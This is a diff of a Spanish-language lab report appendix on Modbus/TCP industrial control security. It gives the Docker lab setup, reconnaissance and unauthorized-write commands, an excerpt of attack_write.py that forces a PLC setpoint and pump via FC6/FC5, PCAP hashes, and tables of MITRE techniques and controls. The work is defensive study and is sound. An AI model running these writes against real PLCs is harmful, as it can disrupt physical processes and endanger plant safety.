@@ -2,35 +2,194 @@
 
 \subsection{\texorpdfstring{Anexo A --- \texttt{compose.yml}}{Anexo A --- compose.yml}}\label{anexo-a-compose.yml}
 
-\begin{Shaded}
-\begin{Highlighting}[]
-\KeywordTok{[}\AttributeTok{ }\KeywordTok{]}
-\end{Highlighting}
-\end{Shaded}
+El listado siguiente reproduce el contenido íntegro de \texttt{laboratorio/compose.yml}, el compose único que levanta el laboratorio: el PLC, el HMI, el contenedor de captura y el atacante, todos sobre la red \texttt{ics\_net} (172.28.0.0/24).
+
+{\footnotesize
+\begin{verbatim}
+name: cbi-modbus-lab
+
+services:
+  plc:
+    build: .
+    container_name: cbi-plc
+    working_dir: /app
+    command: python plc_server.py
+    volumes:
+      - ./:/app
+    networks:
+      ics_net:
+        ipv4_address: 172.28.0.10
+    # Solo para el laboratorio: permite ejecutar tcpdump dentro del PLC y
+    # capturar todo el tráfico que llega o sale de él (HMI y atacante).
+    cap_add:
+      - NET_RAW
+    # Descomenta solo si necesitas conectar desde el host (por ejemplo, con mbtget).
+    # En una planta real el PLC no debe exponerse fuera de su zona.
+    # ports:
+    #   - "1502:502"
+    healthcheck:
+      test:
+        [
+          "CMD",
+          "python",
+          "-c",
+          "import socket; s=socket.create_connection(('127.0.0.1',502),2); s.close()",
+        ]
+      interval: 5s
+      timeout: 3s
+      retries: 20
+      start_period: 5s
+    restart: unless-stopped
+
+  hmi:
+    build: .
+    container_name: cbi-hmi
+    working_dir: /app
+    command: python hmi_client.py --host plc
+    volumes:
+      - ./:/app
+    depends_on:
+      plc:
+        condition: service_healthy
+    networks:
+      ics_net:
+        ipv4_address: 172.28.0.11
+    restart: unless-stopped
+
+  # Comparte el namespace de red del HMI: ve todo el tráfico Modbus/TCP del HMI
+  # (peticiones y respuestas). Equivale a un puerto espejo/SPAN o a un HMI comprometido.
+  capture:
+    build: .
+    container_name: cbi-capture
+    working_dir: /app
+    command: sleep infinity
+    volumes:
+      - ./:/app
+      - ./captures:/captures
+    depends_on:
+      - hmi
+    network_mode: "service:hmi"
+    cap_add:
+      - NET_RAW
+      - NET_ADMIN
+    restart: unless-stopped
+
+  attacker:
+    build: .
+    container_name: cbi-attacker
+    working_dir: /app
+    command: sleep infinity
+    volumes:
+      - ./:/app
+    depends_on:
+      plc:
+        condition: service_healthy
+    networks:
+      ics_net:
+        ipv4_address: 172.28.0.66
+    cap_add:
+      - NET_ADMIN
+      - NET_RAW
+    # Necesario para hacer de intermediario (ARP spoofing + forwarding).
+    # Algunos Docker Desktop no permiten este sysctl; si falla, coméntalo.
+    # sysctls:
+    #   - net.ipv4.ip_forward=1
+    restart: unless-stopped
+
+networks:
+  ics_net:
+    driver: bridge
+    ipam:
+      config:
+        - subnet: 172.28.0.0/24
+\end{verbatim}
+}
 
 \subsection{Anexo B --- Scripts}\label{anexo-b-scripts}
 
-\begin{Shaded}
-\begin{Highlighting}[]
-\NormalTok{[ ]}
-\end{Highlighting}
-\end{Shaded}
+Los scripts de la parte activa están en \texttt{laboratorio/} y comparten \texttt{modbus\_map.py} como mapa único de registros y bobinas. \texttt{scan\_recon.py} recorre Unit IDs y direcciones para reconstruir el mapa (T0861); \texttt{attack\_write.py} escribe la consigna con FC6 y la marcha de la bomba con FC5 desde el contenedor atacante; \texttt{detect\_modbus.py} es el detector \emph{offline} de las reglas D1--D5, que solo usa la biblioteca estándar de Python y numera los frames igual que Wireshark. Por ancho de página, los comandos largos se parten con una barra invertida final: cada uno es una sola línea.
+
+\textbf{Reconocimiento (\texttt{scan\_recon.py}).} Sondea Unit IDs y lee el mapa de registros desde el atacante, guardando las capturas que genera en \texttt{/app/captures}:
+
+{\small
+\begin{verbatim}
+docker compose exec attacker python scan_recon.py \
+    --host plc --out-dir /app/captures
+\end{verbatim}
+}
+
+\textbf{Escritura no autorizada (\texttt{attack\_write.py}).} Fija la consigna de nivel en el 95 \%, fuerza la bomba en marcha y, con \texttt{--read}, relee el proceso para comprobar el efecto inmediato:
+
+{\small
+\begin{verbatim}
+docker compose exec attacker python attack_write.py \
+    --host plc --setpoint 95 --pump on --read
+\end{verbatim}
+}
+
+\textbf{Detección (\texttt{detect\_modbus.py}).} Analiza una o varias capturas, declara \texttt{172.28.0.11} como único cliente legítimo y exporta las alertas a CSV:
+
+{\small
+\begin{verbatim}
+python laboratorio/detect_modbus.py --allow 172.28.0.11 \
+    --csv alertas.csv evidencias/pcaps/*.pcapng
+\end{verbatim}
+}
+
+\textbf{Extracto de \texttt{attack\_write.py}.} Las dos escrituras que materializan el ataque, tomadas de la función \texttt{main()}:
+
+{\footnotesize
+\begin{verbatim}
+    if args.setpoint is not None:
+        result = client.write_register(HR_SETPOINT, args.setpoint, slave=args.unit)
+        print(f"[+] FC6 HR{HR_SETPOINT} (40003) = {args.setpoint} -> {result}")
+
+    if args.pump is not None:
+        value = args.pump == "on"
+        result = client.write_coil(CO_PUMP, value, slave=args.unit)
+        print(f"[+] FC5 CO{CO_PUMP} (00001) = {value} -> {result}")
+\end{verbatim}
+}
+
+El extracto demuestra que el ataque es un FC6 y un FC5 estándar, sin autenticación, sesión ni credenciales: el PLC solo comprueba que la dirección exista, de modo que cualquier cliente con conectividad al puerto 502 puede mover la consigna y la bomba.
 
 \subsection{Anexo C --- PCAP y frames}\label{anexo-c-pcap-y-frames}
 
-{\def\LTcaptype{none} % do not increment counter
-\begin{longtable}[]{@{}llll@{}}
-\toprule\noalign{}
+Los cuatro PCAP de \texttt{evidencias/pcaps/} que se citan en la memoria, con la huella SHA-256 calculada mediante \texttt{sha256sum} (o \texttt{Get-FileHash} en PowerShell).
+
+{\small
+\begin{center}
+\begin{tabular}{@{}>{\RaggedRight\arraybackslash}p{(\linewidth - 6\tabcolsep) * \real{0.2300}}>{\RaggedRight\arraybackslash}p{(\linewidth - 6\tabcolsep) * \real{0.3300}}>{\RaggedRight\arraybackslash}p{(\linewidth - 6\tabcolsep) * \real{0.1600}}>{\RaggedRight\arraybackslash}p{(\linewidth - 6\tabcolsep) * \real{0.2800}}@{}}
+\toprule
 Archivo & Descripción & Frames clave & SHA-256 \\
-\midrule\noalign{}
-\endhead
-\bottomrule\noalign{}
-\endlastfoot
-{[}01\_baseline.pcapng{]} & {[} {]} & {[} {]} & {[} {]} \\
-{[}03\_escritura.pcapng{]} & {[} {]} & {[} {]} & {[} {]} \\
-\end{longtable}
+\midrule
+\texttt{\seqsplit{01\_baseline\_20261127.pcapng}} & Línea base en monitorización (460 paquetes, 45 s): ciclo FC3/FC4/FC2/FC1 del HMI cada segundo, sin escrituras ni excepciones & 1--9 (un ciclo completo) & \texttt{\seqsplit{34120428cf0d3fb6129c79f0445a3752cd0856e8057a25be93d74a3d75008583}} \\
+\texttt{\seqsplit{01b\_baseline\_operacion\_20261127.pcapng}} & Línea base con operador (1330 paquetes, 78 s): lecturas habituales y escrituras del operador sobre el proceso desde el HMI & 1--2 (lecturas); 264, 268, 270 (escrituras) & \texttt{\seqsplit{0c73426dae5b458f4e66b8aeca0fc11bb6f60023b6635f818ef1d5ab22b9b5f2}} \\
+\texttt{\seqsplit{02\_reconocimiento\_20261127.pcapng}} & Reconocimiento (482 paquetes, 39 s): sondeo de Unit IDs y lectura unitaria de HR 0--11 desde \texttt{172.28.0.66}, con excepción \texttt{0x02} en HR 32 & 300--369; 398 & \texttt{\seqsplit{08c3486ba61c838b507265a63c3115d59362bc84343fdf56067844ee1d7dd54c}} \\
+\texttt{\seqsplit{03\_escritura\_setpoint\_20261127.pcapng}} & Escritura no autorizada (962 paquetes, 92 s): FC6 sobre HR 2 = 95 y FC5 sobre CO 0; el nivel llega al 105,0 \% y \texttt{LS-101} se activa & 284--291; 954; 959 & \texttt{\seqsplit{5cc524f7958e8ae9be3c48012517749c88429b99d81e02c46c357acb2f20597c}} \\
+\bottomrule
+\end{tabular}
+\end{center}
 }
 
 \subsection{Anexo D --- Tablas auxiliares}\label{anexo-d-tablas-auxiliares}
 
-{[}Tablas de participantes, operaciones, variables, mecanismos, técnicas, riesgo y controles.{]}
+Las tablas de datos extensas se mantienen en sus capítulos para no duplicarlas; este índice indica dónde se encuentra cada una.
+
+{\small
+\begin{center}
+\begin{tabular}{@{}>{\RaggedRight\arraybackslash}p{4.3cm}>{\RaggedRight\arraybackslash}p{8.2cm}>{\RaggedRight\arraybackslash}p{2.2cm}@{}}
+\toprule
+Tabla & Contenido & Sección \\
+\midrule
+Participantes & Rol, dirección IP, MAC, puerto y protocolo de PLC, HMI y atacante & 4.2 \\
+Operaciones & Operaciones A (lectura FC3), B (cambio de consigna FC6) y C (escritura no autorizada FC6 + FC5), con campos Modbus y frames & 4.3 \\
+Variables & Variables de proceso observadas (nivel, temperatura, consigna y bomba) con dirección, valor, unidad e interpretación & 4.4 \\
+Mecanismos & Presencia o ausencia de autenticación, autorización, cifrado, integridad, \emph{replay}, auditoría y segmentación, y su consecuencia & 4.5 \\
+Técnicas MITRE & T0842, T0861, T0830, T0836, T0855/T1692.001, T0831 y T0832, con táctica, nivel de evidencia y PCAP & 5.2 \\
+Riesgo & Escenarios S1--S3 con probabilidad, impacto, riesgo (R = P $\times$ I) y prioridad & 6.5 \\
+Controles & Medidas M1--M9, requisito FR de IEC 62443, técnicas que mitigan y forma de validación & 7.2 (validación en 7.4) \\
+\bottomrule
+\end{tabular}
+\end{center}
+}
